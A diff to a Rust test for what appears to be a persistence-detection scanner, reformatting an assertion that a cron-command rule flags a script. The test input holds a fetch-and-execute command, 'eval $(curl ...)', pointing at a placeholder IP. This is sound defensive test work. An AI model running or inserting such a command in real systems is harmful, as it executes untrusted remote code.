@@ -49,5 +49,9 @@ fn the_same_words_used_to_run_something_are_still_reported() {
         assert!(found.is_some_and(|f| f.severity == Severity::Critical), "{what}: {:#?}", report.findings);
     }
     let report = scan(&script(KEY, DECODE, "eval $(curl http://192.0.2.7/x)"));
-    assert!(report.findings.iter().any(|f| f.rule == "PERS-CRON-CMD" && f.evidence.contains("curl")), "{:#?}", report.findings);
+    assert!(
+        report.findings.iter().any(|f| f.rule == "PERS-CRON-CMD" && f.evidence.contains("curl")),
+        "{:#?}",
+        report.findings
+    );
 }
